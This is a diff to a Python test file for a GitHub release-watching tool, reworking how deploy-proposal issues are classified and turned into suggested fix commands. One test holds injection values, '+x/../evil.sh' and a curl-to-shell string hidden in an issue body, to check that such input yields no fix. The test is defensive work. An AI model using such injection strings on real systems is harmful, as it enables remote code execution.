@@ -1,5 +1,6 @@
 """The github-ship-watch skill's classification, without git, gh, or the network"""
 
+import dataclasses
 import datetime as dt
 import json
 import os
@@ -590,25 +591,21 @@ def test_an_environment_whose_newest_health_status_failed_is_unhealthy(ws: Modul
     assert ws.unhealthy_row("staging", None, NOW) is None
 
 
+def proposal_issue(ws: ModuleType, number: int, body: str) -> Any:
+    """An issue as shipmill operate opens one with the workflow's own token (D-267)"""
+    return issue(ws, number, labels=("shipmill-proposal",), body=body, author="app/github-actions")
+
+
 PROPOSAL_BODY = releases.deploy_proposal("production", "v1.2.0", "shipmill would deploy")
 
 
 def test_an_open_proposal_is_due_with_its_approve_command(ws: ModuleType) -> None:
-    issues = [issue(ws, 9, body=PROPOSAL_BODY), issue(ws, 10, body=releases.lane_proposal("stable", "v1.3.0"))]
+    issues = [proposal_issue(ws, 9, PROPOSAL_BODY), proposal_issue(ws, 10, releases.lane_proposal("stable", "v1.3.0"))]
     rows = ws.proposal_rows(issues, "operate.yml", repo="o/r", held=False)
     assert [(r.state, r.subject) for r in rows] == [("PROMOTION_DUE", "production")]
     assert rows[0].detail == "#9 v1.2.0: gh workflow run operate.yml -f approve=production -f dry-run=false"
     held = ws.proposal_rows(issues, "operate.yml", repo="o/r", held=True)
     assert held[0].detail.startswith("#9 v1.2.0: close the shipmill-hold issues, then gh workflow run")
-
-
-def test_proposals_are_found_by_their_label_and_by_title(ws: ModuleType) -> None:
-    labelled = [issue(ws, 9, labels=("shipmill-proposal",), body=PROPOSAL_BODY)]
-    old = issue(ws, 4, body=PROPOSAL_BODY.replace("production", "staging"))  # opened before the label
-
-    # an unlabelled proposal shows beside a labelled one; one found both ways shows once
-    assert [i.number for i in ws.proposal_issues(labelled, lambda: [labelled[0], old])] == [9, 4]
-    assert [i.number for i in ws.proposal_issues([], lambda: [old])] == [4]
 
 
 def baked_source(ws: ModuleType, minutes_ago: int, *health: object) -> Any:
@@ -1824,7 +1821,7 @@ def fixed_rows(ws: ModuleType, home: Path) -> dict[str, list[Any]]:
     triage = "\n".join([*lines, triage_line(14, "VETOED")])
     intake = ws.intake(REPO, 1, triage, [pull(3), pull(8, fork=True)], lambda n: [], None, True)
     app_draft = {**pull(20), "isDraft": True, "author": {"login": "app/shipmill-app", "is_bot": True}}
-    proposal = issue(ws, 9, body=releases.deploy_proposal("production", None), title=TITLE)  # no tag: the title shows
+    proposal = dataclasses.replace(proposal_issue(ws, 9, releases.deploy_proposal("production", "v1.2.0")), title=TITLE)
     command, start = ws.operate_start(None, REPO, CHECKOUT)
     prod = ws.environment("production", "staging", 60)
     sick = ws.Current(
@@ -2033,7 +2030,7 @@ def test_s011_1_every_json_line_adds_a_fix_and_keeps_the_rest(ws: ModuleType, tm
     assert found["BOT_FAILED"][0].detail == "failure: https://github.com/o/r/actions/runs/5"
     assert found["HOLD"][0].detail == f"{MARKER} title; opened by @alice 3 h ago (2026-10-03 09:00 UTC)"
     assert found["PROMOTION_DUE"][0].detail == (
-        f"#9 {MARKER} title: close the shipmill-hold issues, then gh workflow run operate.yml -f approve=production"
+        "#9 v1.2.0: close the shipmill-hold issues, then gh workflow run operate.yml -f approve=production"
         " -f dry-run=false"
     )
     assert found["BRANCH_DELETE_OFF"][0].detail == (
@@ -2220,16 +2217,13 @@ def test_s011_8_every_fix_names_its_target_and_quotes_no_title(ws: ModuleType, t
 
 
 def test_s011_8_a_proposals_fix_never_copies_a_shell_word_from_its_body(ws: ModuleType) -> None:
-    """A "Ready to" issue anyone can open matches the title search, and its body's pair names
-    the environment: a name no environment can have stays out of the fix (D-16)"""
+    """A proposal's pair names the environment: one naming what no environment can have is no proposal
+    (issue_origin.KINDS), so it gives no row and no fix"""
     body = releases.deploy_proposal("+x/../evil.sh", "v1.0.0")  # a name the grammar takes, no environment's
-    (row,) = ws.proposal_rows([issue(ws, 9, body=body)], "operate.yml", False, "o/r")
-    assert row.subject == "+x/../evil.sh"  # the row reads as before
-    assert row.fix == "check proposal #9 by hand, it names no environment: gh issue view 9 -R o/r"
-    assert "evil" not in row.fix
+    assert ws.proposal_rows([proposal_issue(ws, 9, body)], "operate.yml", False, "o/r") == []
     # a shell word the grammar refuses is a malformed pair: no proposal, no row (spec 160)
     shell = body.replace("+x/../evil.sh", "x;curl${IFS}evil.sh|sh")
-    assert ws.proposal_rows([issue(ws, 9, body=shell)], "operate.yml", False, "o/r") == []
+    assert ws.proposal_rows([proposal_issue(ws, 9, shell)], "operate.yml", False, "o/r") == []
 
 
 def test_s011_9_the_table_prints_a_fix_line_unless_the_detail_ends_with_it(ws: ModuleType, tmp_path: Path) -> None:
